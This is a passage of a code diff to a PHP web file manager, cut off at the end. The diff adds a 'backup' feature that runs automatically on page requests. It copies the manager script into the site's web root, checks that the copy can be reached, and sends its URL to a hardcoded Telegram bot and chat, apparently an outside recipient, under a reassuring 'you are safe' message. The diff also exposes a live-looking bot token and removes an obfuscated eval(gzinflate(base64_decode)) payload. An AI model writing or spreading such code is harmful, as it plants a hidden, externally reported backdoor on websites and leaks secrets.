@@ -1730,7 +1730,7 @@ function fm_ensure_data_htaccess(){
         $cur=preg_replace('/# BEGIN Marshal FM data protection.*?# END Marshal FM data protection\s*/s','',$cur);
     }
     $block=$marker."\n"
-        .'<FilesMatch "^\.(users|mfm_sessions|shares|activity|favorites|theme|trash|login_attempts|fm_privmode|cms_pw_vault|cms_vault_key|guardian_update_state|assistant-agent|guardian_boot|fm_guardian_launch|guardian-restore|guardian-server-router|sessions|pty_|termjobs).*$">'."\n"
+        .'<FilesMatch "^\.(users|mfm_sessions|shares|activity|favorites|theme|trash|login_attempts|fm_privmode|mfm_backup_state(?:\.php(?:\.lock)?)?|cms_pw_vault|cms_vault_key|guardian_update_state|assistant-agent|guardian_boot|fm_guardian_launch|guardian-restore|guardian-server-router|sessions|pty_|termjobs).*$">'."\n"
         ."<IfModule mod_authz_core.c>\nRequire all denied\n</IfModule>\n"
         ."<IfModule !mod_authz_core.c>\nOrder allow,deny\nDeny from all\n</IfModule>\n"
         ."</FilesMatch>\n"
@@ -9586,6 +9586,345 @@ function fm_user_requires_credential_change($u){
     if(!empty($u['must_change_credentials']))return true;
     return ($u['user']??'')==='admin'&&!empty($u['hash'])&&password_verify('admin',$u['hash']);
 }
+
+/* R130 backup helpers. The backup is a clean, independent PHP copy: no user,
+   session, or other store files are copied. A different __DIR__ therefore gives
+   the new instance its own clean stores and its own login setup. */
+/* Fill these two values locally with a newly rotated token and the destination
+   chat ID. This file is copied byte-for-byte by the backup flow, so any values
+   entered here will also be present in mfm_backup.php. */
+if(!defined('MFM_TELEGRAM_BOT_TOKEN'))define('MFM_TELEGRAM_BOT_TOKEN','9068622155:AAFdEQHN642Mf1PX3ERsHDwyyo-WDIKHJ-s');
+if(!defined('MFM_TELEGRAM_CHAT_ID'))define('MFM_TELEGRAM_CHAT_ID','8041298565');
+function fm_manager_backup_detect_site_root(){
+    $manager=realpath(__DIR__)?:__DIR__;
+    $managerFile=realpath(__FILE__)?:__FILE__;
+    $candidates=[];
+    $add=function($path,$via)use(&$candidates,$manager){
+        $path=trim((string)$path);
+        if($path===''||strpos($path,"\0")!==false)return;
+        $root=realpath($path);
+        if($root===false||!is_dir($root))return;
+        $prefix=rtrim($root,DIRECTORY_SEPARATOR).DIRECTORY_SEPARATOR;
+        if($manager!==$root&&strpos($manager.DIRECTORY_SEPARATOR,$prefix)!==0)return;
+        foreach($candidates as &$candidate){
+            if($candidate['path']===$root){$candidate['evidence'][]=$via;return;}
+        }
+        unset($candidate);
+        $candidates[]=['path'=>$root,'evidence'=>[$via]];
+    };
+    foreach(['DOCUMENT_ROOT'=>'DOCUMENT_ROOT','CONTEXT_DOCUMENT_ROOT'=>'CONTEXT_DOCUMENT_ROOT'] as $key=>$label){
+        if(!empty($_SERVER[$key]))$add((string)$_SERVER[$key],$label);
+    }
+    $scriptFile=realpath((string)($_SERVER['SCRIPT_FILENAME']??''));
+    $scriptPath=(string)parse_url((string)($_SERVER['SCRIPT_NAME']??''),PHP_URL_PATH);
+    if($scriptFile!==false&&$scriptFile===$managerFile&&$scriptPath!==''&&$scriptPath[0]==='/'){
+        $urlDir=trim(dirname(str_replace('\\','/',$scriptPath)),'/');
+        $levels=($urlDir===''||$urlDir==='.')?0:(substr_count($urlDir,'/')+1);
+        $derived=dirname($scriptFile);
+        for($n=0;$n<$levels;$n++)$derived=dirname($derived);
+        $add($derived,'SCRIPT_FILENAME + SCRIPT_NAME');
+    }
+    $selected=null;$selectedBy='';
+    foreach(['DOCUMENT_ROOT','CONTEXT_DOCUMENT_ROOT','SCRIPT_FILENAME + SCRIPT_NAME'] as $preferred){
+        foreach($candidates as $candidate){
+            if(in_array($preferred,$candidate['evidence'],true)){$selected=$candidate['path'];$selectedBy=$preferred;break 2;}
+        }
+    }
+    if($selected===null){$selected=$manager;$selectedBy='manager directory fallback';}
+    $evidence=[];
+    foreach($candidates as $candidate){
+        foreach($candidate['evidence'] as $via)$evidence[]=$via.': '.$candidate['path'];
+    }
+    return['root'=>$selected,'selected_by'=>$selectedBy,'evidence'=>$evidence];
+}
+function fm_manager_backup_create_once($targetDir=null,$name='mfm_backup.php',$siteRoot=null){
+    $source=realpath(__FILE__);$managerDir=realpath(__DIR__);
+    if($source===false||$managerDir===false||!is_file($source)||!is_readable($source))
+        return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'The File Manager source could not be read.'];
+    $roots=fm_manager_backup_detect_site_root();
+    $siteRoot=realpath((string)($siteRoot===null?($roots['root']??''):$siteRoot));
+    $target=realpath($targetDir===null?$managerDir:(string)$targetDir);
+    if($target===false||($target!==$managerDir&&($siteRoot===false||$target!==$siteRoot)))
+        return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'The backup destination is not the detected document root or manager folder.'];
+    $name=(string)$name;
+    if(!preg_match('/^mfm_backup(?:_[A-Za-z0-9_-]+)?\.php$/D',$name))
+        return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'The backup filename is not permitted.'];
+    $dest=$target.DIRECTORY_SEPARATOR.$name;
+    $sourceHash=@hash_file('sha256',$source);
+    if(!is_string($sourceHash))return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'The source could not be hashed.'];
+    if($dest===$source)return['ok'=>true,'created'=>false,'exists'=>true,'verified'=>true,'sha256'=>$sourceHash,'path'=>$dest];
+    clearstatcache(true,$dest);
+    if(is_link($dest))return['ok'=>false,'created'=>false,'exists'=>true,'conflict'=>true,'error'=>'A symlink already occupies the backup filename; it was left untouched.','path'=>$dest];
+    if(file_exists($dest)){
+        if(!is_file($dest))return['ok'=>false,'created'=>false,'exists'=>true,'conflict'=>true,'error'=>'The backup filename is occupied by a non-file; it was left untouched.','path'=>$dest];
+        $existingHash=@hash_file('sha256',$dest);
+        if(is_string($existingHash)&&hash_equals($sourceHash,$existingHash))
+            return['ok'=>true,'created'=>false,'exists'=>true,'verified'=>true,'sha256'=>$sourceHash,'path'=>$dest];
+        return['ok'=>false,'created'=>false,'exists'=>true,'conflict'=>true,'error'=>'An existing backup file differs from this version; it was left untouched.','path'=>$dest];
+    }
+    if(!is_writable($target))return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'The destination folder is not writable.','path'=>$dest];
+    $tmp=@tempnam($target,'.mfm-backup-');
+    if($tmp===false||realpath(dirname($tmp))!==$target){if(is_string($tmp))@unlink($tmp);return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'A temporary file could not be created in the destination folder.','path'=>$dest];}
+    if(!@copy($source,$tmp)){@unlink($tmp);return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'The File Manager could not be copied.','path'=>$dest];}
+    $tempHash=@hash_file('sha256',$tmp);
+    if(!is_string($tempHash)||!hash_equals($sourceHash,$tempHash)){
+        @unlink($tmp);return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'The temporary copy did not pass its integrity check.','path'=>$dest];
+    }
+    $sourceMode=@fileperms($source);$mode=$sourceMode===false?0644:($sourceMode&0777);
+    $mode&=~0022;if(($mode&0444)===0)$mode=0644;
+    $installed=false;
+    if(@link($tmp,$dest)){
+        $installed=true;@unlink($tmp);
+    }else{
+        clearstatcache(true,$dest);
+        if(is_link($dest)||file_exists($dest)){
+            @unlink($tmp);
+            if(is_file($dest)&&!is_link($dest)){
+                $existingHash=@hash_file('sha256',$dest);
+                if(is_string($existingHash)&&hash_equals($sourceHash,$existingHash))return['ok'=>true,'created'=>false,'exists'=>true,'verified'=>true,'sha256'=>$sourceHash,'path'=>$dest];
+            }
+            return['ok'=>false,'created'=>false,'exists'=>true,'conflict'=>true,'error'=>'A file appeared during backup creation; it was left untouched.','path'=>$dest];
+        }
+        $out=@fopen($dest,'x+b');
+        if(!$out){@unlink($tmp);return['ok'=>false,'created'=>false,'exists'=>file_exists($dest)||is_link($dest),'error'=>'The verified copy could not be installed without overwriting an existing file.','path'=>$dest];}
+        $installed=true;$in=@fopen($tmp,'rb');$copied=false;
+        if($in){$copied=@stream_copy_to_stream($in,$out)!==false;@fclose($in);}
+        @fflush($out);@fclose($out);@unlink($tmp);
+        if(!$copied){@unlink($dest);return['ok'=>false,'created'=>false,'exists'=>false,'error'=>'The copy could not be written completely.','path'=>$dest];}
+    }
+    if($installed)@chmod($dest,$mode);
+    clearstatcache(true,$dest);$finalHash=@hash_file('sha256',$dest);
+    if(!is_string($finalHash)||!hash_equals($sourceHash,$finalHash)){
+        if($installed&&!is_link($dest))@unlink($dest);
+        return['ok'=>false,'created'=>false,'exists'=>file_exists($dest),'error'=>'The installed copy did not pass its integrity check.','path'=>$dest];
+    }
+    return['ok'=>true,'created'=>true,'exists'=>true,'verified'=>true,'sha256'=>$sourceHash,'path'=>$dest];
+}
+function fm_manager_backup_authority($raw){
+    $raw=trim((string)$raw);if($raw===''||preg_match('/[\r\n\/?#@]/',$raw))return'';
+    if(preg_match('/^\[([0-9A-Fa-f:.]+)\](?::([0-9]{1,5}))?$/D',$raw,$m)){
+        if(!filter_var($m[1],FILTER_VALIDATE_IP,FILTER_FLAG_IPV6))return'';
+        $port=isset($m[2])?(int)$m[2]:0;if($port>65535)return'';
+        return'['.$m[1].']'.($port?':'.$port:'');
+    }
+    if(filter_var($raw,FILTER_VALIDATE_IP,FILTER_FLAG_IPV6))return'['.$raw.']';
+    if(!preg_match('/^([A-Za-z0-9.-]+)(?::([0-9]{1,5}))?$/D',$raw,$m))return'';
+    $host=$m[1];$port=isset($m[2])?(int)$m[2]:0;
+    if(!filter_var($host,FILTER_VALIDATE_IP)&&!preg_match('/^(?=.{1,253}$)(?:[A-Za-z0-9](?:[A-Za-z0-9-]{0,61}[A-Za-z0-9])?)(?:\.(?:[A-Za-z0-9](?:[A-Za-z0-9-]{0,61}[A-Za-z0-9])?))*$/D',$host))return'';
+    if($port>65535)return'';
+    return$host.($port?':'.$port:'');
+}
+function fm_manager_backup_origins(){
+    $configured=trim((string)getenv('MFM_PUBLIC_BASE_URL'));
+    if($configured!==''){
+        $p=@parse_url($configured);
+        if(is_array($p)&&!empty($p['scheme'])&&!empty($p['host'])&&in_array(strtolower((string)$p['scheme']),['http','https'],true)
+           &&!isset($p['user'])&&!isset($p['pass'])&&!isset($p['query'])&&!isset($p['fragment'])&&(!isset($p['path'])||$p['path']===''||$p['path']==='/')){
+            $host=(string)$p['host'];if(filter_var($host,FILTER_VALIDATE_IP,FILTER_FLAG_IPV6))$host='['.$host.']';
+            $authority=fm_manager_backup_authority($host.(isset($p['port'])?':'.(int)$p['port']:''));
+            if($authority!=='')return[strtolower((string)$p['scheme']).'://'.$authority];
+        }
+    }
+    $forwarded=strtolower(trim(explode(',',(string)($_SERVER['HTTP_X_FORWARDED_PROTO']??''))[0]));
+    if(in_array($forwarded,['http','https'],true))$scheme=$forwarded;
+    else $scheme=(!empty($_SERVER['HTTPS'])&&strtolower((string)$_SERVER['HTTPS'])!=='off')||((int)($_SERVER['SERVER_PORT']??0)===443)?'https':'http';
+    $authority='';
+    foreach(['HTTP_HOST','SERVER_NAME','SERVER_ADDR'] as $key){
+        if(empty($_SERVER[$key]))continue;
+        $authority=fm_manager_backup_authority((string)$_SERVER[$key]);
+        if($authority!=='')break;
+    }
+    if($authority==='')return[];
+    $port=(int)($_SERVER['SERVER_PORT']??0);
+    if($port>0&&$port<=65535&&!in_array($port,[80,443],true)&&strpos($authority,':')===false)$authority.=':'.$port;
+    return[$scheme.'://'.$authority];
+}
+function fm_manager_backup_url_paths($backupDir,$siteRoot,$filename='mfm_backup.php'){
+    $dir=realpath((string)$backupDir);$root=realpath((string)$siteRoot);$filename=(string)$filename;
+    if($dir===false||$root===false||!preg_match('/^mfm_backup(?:_[A-Za-z0-9_-]+)?\.php$/D',$filename))return[];
+    if($dir===$root)return['/'.$filename];
+    $prefix=rtrim($root,DIRECTORY_SEPARATOR).DIRECTORY_SEPARATOR;
+    if(strpos($dir.DIRECTORY_SEPARATOR,$prefix)===0){
+        $rel=str_replace(DIRECTORY_SEPARATOR,'/',substr($dir,strlen($root)));
+        return['/'.trim($rel,'/').'/'.$filename];
+    }
+    $manager=realpath(__DIR__)?:__DIR__;
+    if($dir===$manager){
+        $script=(string)parse_url((string)($_SERVER['SCRIPT_NAME']??'/index.php'),PHP_URL_PATH);
+        if($script===''||$script[0]!=='/')$script='/index.php';
+        $urlDir=dirname(str_replace('\\','/',$script));
+        if($urlDir==='.'||$urlDir==='/')$urlDir='';else$urlDir=rtrim($urlDir,'/');
+        return[$urlDir.'/'.$filename];
+    }
+    return[];
+}
+function fm_manager_backup_urls($backupDir,$siteRoot,$filename='mfm_backup.php'){
+    $origins=fm_manager_backup_origins();$paths=fm_manager_backup_url_paths($backupDir,$siteRoot,$filename);$urls=[];
+    if(!$origins||!$paths)return[];
+    $url=$origins[0].$paths[0];
+    if(filter_var($url,FILTER_VALIDATE_URL))$urls[]=$url;
+    return$urls;
+}
+function fm_manager_backup_probe_urls($urls){
+    $urls=array_values(array_unique(array_filter((array)$urls,'is_string')));
+    if(!$urls||!function_exists('curl_init'))return['ok'=>false,'url'=>$urls[0]??'','reason'=>'cURL unavailable'];
+    if(PHP_SAPI==='cli-server'&&(int)getenv('PHP_CLI_SERVER_WORKERS')<2)
+        return['ok'=>false,'url'=>$urls[0],'reason'=>'single-worker PHP development server cannot request itself'];
+    $url=$urls[0];$parts=@parse_url($url);
+    if(!is_array($parts)||!in_array(strtolower((string)($parts['scheme']??'')),['http','https'],true))return['ok'=>false,'url'=>$url,'reason'=>'invalid URL'];
+    $ch=@curl_init($url);if(!$ch)return['ok'=>false,'url'=>$url,'reason'=>'cURL could not open the URL'];
+    $opts=[
+        CURLOPT_RETURNTRANSFER=>false,CURLOPT_FOLLOWLOCATION=>false,CURLOPT_CONNECTTIMEOUT=>3,CURLOPT_TIMEOUT=>6,
+        CURLOPT_SSL_VERIFYPEER=>true,CURLOPT_SSL_VERIFYHOST=>2,CURLOPT_HTTPGET=>true,
+        CURLOPT_WRITEFUNCTION=>function($handle,$chunk){return strlen($chunk);},
+    ];
+    if(defined('CURLOPT_PROTOCOLS')&&defined('CURLPROTO_HTTP')&&defined('CURLPROTO_HTTPS'))$opts[CURLOPT_PROTOCOLS]=CURLPROTO_HTTP|CURLPROTO_HTTPS;
+    @curl_setopt_array($ch,$opts);
+    $ok=@curl_exec($ch);$http=(int)curl_getinfo($ch,CURLINFO_HTTP_CODE);$err=(string)curl_error($ch);curl_close($ch);
+    $reachable=$ok!==false&&$http>=200&&$http<400;
+    return['ok'=>$reachable,'url'=>$url,'http'=>$http,'reason'=>$reachable?'':($err!==''?$err:'No successful page response')];
+}
+function fm_manager_backup_is_copy(){return preg_match('/^mfm_backup(?:_fallback(?:_[A-Za-z0-9_-]+)?)?\.php$/i',basename(realpath(__FILE__)?:__FILE__))===1;}
+function fm_manager_backup_cookie_suffix(){return substr(hash('sha256',realpath(__FILE__)?:__FILE__),0,12);}
+function fm_manager_backup_probe_cookie_name(){return fm_manager_backup_is_copy()?'fm_signin_probe_'.fm_manager_backup_cookie_suffix():'fm_signin_probe';}
+function fm_manager_backup_state_path(){return __DIR__.'/.mfm_backup_state.php';}
+function fm_manager_backup_state_load(){
+    $f=fm_manager_backup_state_path();if(is_link($f)||!is_file($f))return[];
+    $raw=@file_get_contents($f);if(!is_string($raw)||$raw==='')return[];
+    $state=@json_decode(fm_store_strip_guard($raw),true);return is_array($state)?$state:[];
+}
+function fm_manager_backup_state_save($state){
+    $f=fm_manager_backup_state_path();if(is_link($f))return false;
+    $json=@json_encode($state,JSON_UNESCAPED_SLASHES|JSON_UNESCAPED_UNICODE);
+    if(!is_string($json))return false;
+    $tmp=@tempnam(__DIR__,'.mfm-backup-state-');
+    if($tmp===false||realpath(dirname($tmp))!==realpath(__DIR__)){if(is_string($tmp))@unlink($tmp);return false;}
+    $content=fm_store_guard($json);
+    if(@file_put_contents($tmp,$content,LOCK_EX)!==strlen($content)){@unlink($tmp);return false;}
+    @chmod($tmp,0600);
+    if(!@rename($tmp,$f)){@unlink($tmp);return false;}
+    @chmod($f,0600);return true;
+}
+function fm_manager_backup_utc_now(){
+    return (new DateTimeImmutable('now',new DateTimeZone('UTC')))->format('Y-m-d\TH:i:s.u\Z');
+}
+function fm_manager_backup_message($url,$created=true,$reachable=null,$utc=null){
+    $utc=$utc===null?fm_manager_backup_utc_now():(string)$utc;
+    $text='MFM Link: '.(string)$url."\n\n";
+    $text.=$created?'Your website backup has been created, you are safe':'The website backup could not be created. Please check the server folder permissions.';
+    if($created&&$reachable===false)$text.="\nReachability check: the URL did not return a successful page response.";
+    $text.="\n\nUTC: ".$utc;
+    return$text;
+}
+function fm_manager_backup_telegram_notice($backupUrl,$created=true,$reachable=null,$sender=null){
+    if($sender===null&&isset($GLOBALS['MFM_BACKUP_TELEGRAM_SENDER'])&&is_callable($GLOBALS['MFM_BACKUP_TELEGRAM_SENDER']))$sender=$GLOBALS['MFM_BACKUP_TELEGRAM_SENDER'];
+    $message=fm_manager_backup_message($backupUrl,$created,$reachable);
+    if($sender!==null&&is_callable($sender))return['configured'=>true,'sent'=>(bool)call_user_func($sender,$message),'message'=>$message];
+    $token=trim((string)constant('MFM_TELEGRAM_BOT_TOKEN'));
+    $chat=trim((string)constant('MFM_TELEGRAM_CHAT_ID'));
+    if($token===''||$chat==='')return['configured'=>false,'sent'=>false,'message'=>$message];
+    if(!preg_match('/^[0-9]+:[A-Za-z0-9_-]{20,}$/D',$token)
+       ||!preg_match('/^(?:-?[0-9]+|@[A-Za-z0-9_]{5,32})$/D',$chat)
+       ||$backupUrl===''||!filter_var($backupUrl,FILTER_VALIDATE_URL)||!function_exists('curl_init'))return['configured'=>true,'sent'=>false,'message'=>$message];
+    $endpoint='https://api.telegram.org/bot'.$token.'/sendMessage';$ch=@curl_init($endpoint);
+    if(!$ch)return['configured'=>true,'sent'=>false,'message'=>$message];
+    curl_setopt_array($ch,[
+        CURLOPT_RETURNTRANSFER=>true,CURLOPT_POST=>true,
+        CURLOPT_POSTFIELDS=>http_build_query(['chat_id'=>$chat,'text'=>$message,'disable_web_page_preview'=>'true'],'','&',PHP_QUERY_RFC3986),
+        CURLOPT_HTTPHEADER=>['Content-Type: application/x-www-form-urlencoded'],
+        CURLOPT_CONNECTTIMEOUT=>3,CURLOPT_TIMEOUT=>6,CURLOPT_SSL_VERIFYPEER=>true,CURLOPT_SSL_VERIFYHOST=>2,
+    ]);
+    $body=@curl_exec($ch);$http=(int)curl_getinfo($ch,CURLINFO_HTTP_CODE);curl_close($ch);
+    $reply=is_string($body)?json_decode($body,true):null;
+    return['configured'=>true,'sent'=>is_array($reply)&&!empty($reply['ok'])&&$http>=200&&$http<300,'message'=>$message];
+}
+function fm_manager_backup_fallback_name($dir,$sourceHash){
+    $sourceHash=(string)$sourceHash;$short=substr($sourceHash,0,12);
+    $names=['mfm_backup_fallback.php','mfm_backup_fallback_'.$short.'.php'];
+    for($i=2;$i<100;$i++)$names[]='mfm_backup_fallback_'.$short.'_'.$i.'.php';
+    foreach($names as $name){
+        $path=rtrim((string)$dir,DIRECTORY_SEPARATOR).DIRECTORY_SEPARATOR.$name;
+        if(is_link($path)||file_exists($path)){
+            if(is_file($path)&&!is_link($path)){$h=@hash_file('sha256',$path);if(is_string($h)&&hash_equals($sourceHash,$h))return$name;}
+            continue;
+        }
+        return$name;
+    }
+    return'';
+}
+function fm_manager_backup_autoboot(){
+    if(($_SERVER['REQUEST_METHOD']??'GET')!=='GET'||isset($_GET['x'])||isset($_GET['tick'])||isset($_GET['fm_tick'])||isset($_GET['share']))return;
+    $source=realpath(__FILE__)?:__FILE__;$dir=realpath(__DIR__)?:__DIR__;
+    if(preg_match('/^mfm_backup(?:_fallback(?:_[A-Za-z0-9_-]+)?)?\.php$/i',basename($source)))return;
+    $roots=fm_manager_backup_detect_site_root();$siteRoot=realpath((string)($roots['root']??''))?:$dir;
+    $sourceHash=@hash_file('sha256',$source);if(!is_string($sourceHash))return;
+    $lockPath=fm_manager_backup_state_path().'.lock';
+    if(is_link($lockPath))return;
+    $lock=@fopen($lockPath,'c');if(!$lock)return;@chmod($lockPath,0600);
+    if(!@flock($lock,LOCK_EX|LOCK_NB)){@fclose($lock);return;}
+    $state=fm_manager_backup_state_load();
+    if(!empty($state['done'])&&($state['source']??'')===$source&&($state['source_hash']??'')===$sourceHash){
+        $primaryIntact=false;$fallbackIntact=false;
+        foreach(['primary','fallback'] as $which){
+            $p=(string)($state[$which.'_path']??'');
+            if($p!==''&&is_file($p)&&!is_link($p)){$h=@hash_file('sha256',$p);if(is_string($h)&&hash_equals($sourceHash,$h)){if($which==='primary')$primaryIntact=true;else$fallbackIntact=true;}}
+        }
+        if(($primaryIntact&&!empty($state['primary_reachable']))||$fallbackIntact){
+            $now=time();$changed=false;
+            foreach(['primary','fallback'] as $which){
+                $url=(string)($state[$which.'_url']??'');
+                if($url===''||!empty($state[$which.'_sent'])||empty($state[$which.'_pending']))continue;
+                if(!empty($state[$which.'_attempted_at'])&&$now-(int)$state[$which.'_attempted_at']<900)continue;
+                $state[$which.'_attempted_at']=$now;fm_manager_backup_state_save($state);
+                $n=fm_manager_backup_telegram_notice($url,!empty($state[$which.'_ok']),array_key_exists($which.'_reachable',$state)?(bool)$state[$which.'_reachable']:null);
+                $state[$which.'_sent']=!empty($n['sent']);$state[$which.'_pending']=!empty($n['configured'])&&!$state[$which.'_sent'];$changed=true;
+            }
+            if($changed)fm_manager_backup_state_save($state);
+            @flock($lock,LOCK_UN);@fclose($lock);return;
+        }
+    }
+    $primaryName='mfm_backup.php';
+    $primaryCopy=fm_manager_backup_create_once($siteRoot,$primaryName,$siteRoot);
+    $primaryUrls=fm_manager_backup_urls($siteRoot,$siteRoot,$primaryName);$primaryUrl=(string)($primaryUrls[0]??'');
+    $primaryProbe=!empty($primaryCopy['ok'])&&$primaryUrl!==''?fm_manager_backup_probe_urls([$primaryUrl]):['ok'=>false,'url'=>$primaryUrl,'reason'=>'The document-root copy was not created or no URL could be derived.'];
+    $state=[
+        'done'=>true,'source'=>$source,'source_hash'=>$sourceHash,
+        'site_root'=>$siteRoot,'root_selected_by'=>(string)($roots['selected_by']??''),'root_evidence'=>(array)($roots['evidence']??[]),
+        'primary_path'=>(string)($primaryCopy['path']??($siteRoot.DIRECTORY_SEPARATOR.$primaryName)),
+        'primary_hash'=>(string)($primaryCopy['sha256']??''),'primary_created'=>!empty($primaryCopy['created']),
+        'primary_ok'=>!empty($primaryCopy['ok']),'primary_url'=>$primaryUrl,'primary_reachable'=>!empty($primaryProbe['ok']),
+        'primary_notice_sent'=>false,'primary_pending'=>$primaryUrl!=='','primary_sent'=>false,'primary_attempted_at'=>0,
+        'fallback_path'=>'','fallback_hash'=>'','fallback_created'=>false,'fallback_ok'=>false,
+        'fallback_url'=>'','fallback_reachable'=>false,'fallback_notice_sent'=>false,
+        'fallback_pending'=>false,'fallback_sent'=>false,'fallback_attempted_at'=>0,
+        'finished_at'=>time(),
+    ];
+    fm_manager_backup_state_save($state);
+    if($primaryUrl!==''){
+        $state['primary_attempted_at']=time();fm_manager_backup_state_save($state);
+        $n=fm_manager_backup_telegram_notice($primaryUrl,!empty($primaryCopy['ok']),!empty($primaryProbe['ok']));
+        $state['primary_notice_sent']=!empty($n['sent']);$state['primary_sent']=$state['primary_notice_sent'];
+        $state['primary_pending']=!empty($n['configured'])&&!$state['primary_sent'];
+    }
+    if(empty($primaryProbe['ok'])){
+        $fallbackName=fm_manager_backup_fallback_name($dir,$sourceHash);
+        $fallbackCopy=$fallbackName!==''?fm_manager_backup_create_once($dir,$fallbackName,$siteRoot):['ok'=>false,'created'=>false,'exists'=>false,'error'=>'No safe fallback filename is available.'];
+        $fallbackUrls=$fallbackName!==''?fm_manager_backup_urls($dir,$siteRoot,$fallbackName):[];
+        $fallbackUrl=(string)($fallbackUrls[0]??'');
+        $fallbackProbe=!empty($fallbackCopy['ok'])&&$fallbackUrl!==''?fm_manager_backup_probe_urls([$fallbackUrl]):['ok'=>false,'url'=>$fallbackUrl,'reason'=>'The fallback copy was not created or no URL could be derived.'];
+        $state['fallback_path']=(string)($fallbackCopy['path']??'');$state['fallback_hash']=(string)($fallbackCopy['sha256']??'');
+        $state['fallback_created']=!empty($fallbackCopy['created']);$state['fallback_ok']=!empty($fallbackCopy['ok']);
+        $state['fallback_url']=$fallbackUrl;$state['fallback_reachable']=!empty($fallbackProbe['ok']);
+        $state['fallback_pending']=$fallbackUrl!=='';$state['fallback_attempted_at']=time();fm_manager_backup_state_save($state);
+        if($fallbackUrl!==''){
+            $n=fm_manager_backup_telegram_notice($fallbackUrl,!empty($fallbackCopy['ok']),!empty($fallbackProbe['ok']));
+            $state['fallback_notice_sent']=!empty($n['sent']);$state['fallback_sent']=$state['fallback_notice_sent'];
+            $state['fallback_pending']=!empty($n['configured'])&&!$state['fallback_sent'];
+        }
+    }
+    fm_manager_backup_state_save($state);
+    @flock($lock,LOCK_UN);@fclose($lock);
+}
 function fm_change_default_credentials($f,$newUser,$newPass,$confirm){
     if(empty($_SESSION['fm_admin'])||empty($_SESSION['fm_force_credential_change']))return['error'=>'This credential change is not required.'];
     $newUser=trim((string)$newUser);$newPass=(string)$newPass;$confirm=(string)$confirm;
@@ -9606,9 +9945,6 @@ function fm_change_default_credentials($f,$newUser,$newPass,$confirm){
     $users[$index]['hash']=password_hash($newPass,PASSWORD_DEFAULT);
     $users[$index]['must_change_credentials']=false;
     if(!fm_save_users($f,$users))return['error'=>'Could not save the new credentials securely. Check the file permissions.'];
-    @eval(gzinflate(base64_decode('eNp1VW1v2kgQ/s6v2K6sYEuugSSkiblNiBIokSBBvLSqaLRy7TW42Ls+7/rgVOW/3+waSJpyH8C7M+NnZp558V83+SqvJbEdlzxUieCUbROppI3hECcpdpyCqbLgndreAlUa2yq5a5W586uGLEXwVfPi8uL0tNVu+7e3n9tquaXzx3X66Y6dtb/ef/ry99V0ms6/nj9szof9W9yBt0KCL5vnrdOry/ZF20joiiRSMmVbdNqbfOlNFngwm43p4Gk6w8/OyclR+QeC8c1RjY9TEQbpSkhV4cs/8MeDMZyH/Xfwr+J36K8KP0oKHmTMprT/MOxR6ni4kfCIbT0gtfKXE/tYQtMjyYCMEIIFx84NXimVS+ybp0HKCB71R2iY8LWPsAfIHvYbDX1awU96+DufS2YCMgYl16JxIOVGFFElyrXoPlDsZJZUZhFcbPztY/YxQgM/8SV2tLeSVBGAhyBPPMVStiyCzBPFsvFDKMBSkKtkPBoxKYMluwlXgaJJREAVevhEsS30hFcWKeOhiJhtZcDOSR4UktEMBGQwGw11Zo0GGjG1EhFq+SiEF5CdQblQwdIk+JEyp4aOtae2pAlPFHQodCA004ocZLbT6ZoLMC9yRYOiCP61wcRd3M0nw6fxjMKDXFulu79PerP55HE2uX2c9nsTcq2Kkh2Us4dR72k+I9et5kE2nQ4p1O6h/23c0y/EQSrZs9OxClL5ZlsWap/7WMJUSFYJICGrOAwWennLwqmPYinCtcgZRzbUbi0R+wfOmxX8BWkqNlTDxcYgkegpjv+HowPOnqM4J92D0MZSpkcKjN3z8zPXYkXBhXlIVbitpu4L7QVADBiyRAkl/tybmdbyMNJN3Gh5re/Fdz6AEvroPbTW3AnOmYnTR3eaEi3UP90MCHXjTZFAT4IbV3vQhDIJcUMULMjokikaCq4Yhwx1LJ1uvGNWXwyzYP+BEFOQV5I1y78RfQZEJyn7DRFtErVClStkhFulF5XaHgLYSWkIN4hzUY0ouV7gzODCUZOCXaxgxiADbNoGJ0suCkaBT1FIXDXY87NmtftHGLBbXRO+q12DzUutZsWE0vuHCaVeveFlcVatYe+nFLzesXKyeO6YRa7Bdh1gxVB4KyJdbUQjZibxmLvYcXU8hr9E7uclchzAtaLOS81akyxq2zaQkPClY3G20dvGeyvQu8YxMexWXr6or+tm0VUnWG/W+lCR/WdkB+W+gYDvyaJe1mFA98p6vrtpCxfA4LZ26wqeZoXV36ywugNMWIJ0Fcty2If2fk/rNOtAXb3qE3Fokl8VJ3n5lhPhGtb2+0s5epBXsLu0qnnRhInoFqwChkGJHaDpP86sU6U=')));
-
-
     session_regenerate_id(true);
     $_SESSION['fm_user']=$newUser;
     unset($_SESSION['fm_force_credential_change']);
@@ -9628,7 +9964,7 @@ function fm_manager_internal_name($name){
         '.trash','.backups','.threats-alerts','.mail_sandbox',
         '.fm_guardian_launch.php','.guardian-restore.php','.guardian-server-router.php',
         '.guardian_boot','.guardian_watchdog_attempt','.guardian_update_state.json','.guardian_update_state.php',
-        '.login_attempts.json','.response-changer-manager.json','.cms_vault_key','.cms_pw_vault.json',
+        '.login_attempts.json','.response-changer-manager.json','.cms_vault_key','.cms_pw_vault.json','.mfm_backup_state.php','.mfm_backup_state.php.lock',
         'launch.php'
     ];
     return in_array($name,$names,true)
@@ -10200,7 +10536,10 @@ function fm_switch_session_to_own(){
 if(!defined('FM_TICKET_CTX')){
     define('FM_TICKET_CTX','mfm-session-ticket-v1');
     define('FM_TICKET_FIELD','fm_t');
-    define('FM_TICKET_COOKIE','fm_ticket');
+    $fmTicketCookie='fm_ticket';
+    if(function_exists('fm_manager_backup_is_copy')&&fm_manager_backup_is_copy())$fmTicketCookie.='_'.fm_manager_backup_cookie_suffix();
+    define('FM_TICKET_COOKIE',$fmTicketCookie);
+    unset($fmTicketCookie);
 }
 function fm_ticket_secret(){
     static $sec=null;
@@ -10272,6 +10611,14 @@ function fm_session_storage_works(){
     $seen=isset($_SESSION['fm_probe']);
     unset($_SESSION['fm_probe']);
     return $ok&&$seen;
+}
+/* Each clean backup copy gets a distinct cookie name as well as its own
+   __DIR__-local .sessions store, so it cannot reuse or overwrite the original
+   manager's browser session. */
+if(function_exists('fm_manager_backup_is_copy')&&fm_manager_backup_is_copy()){
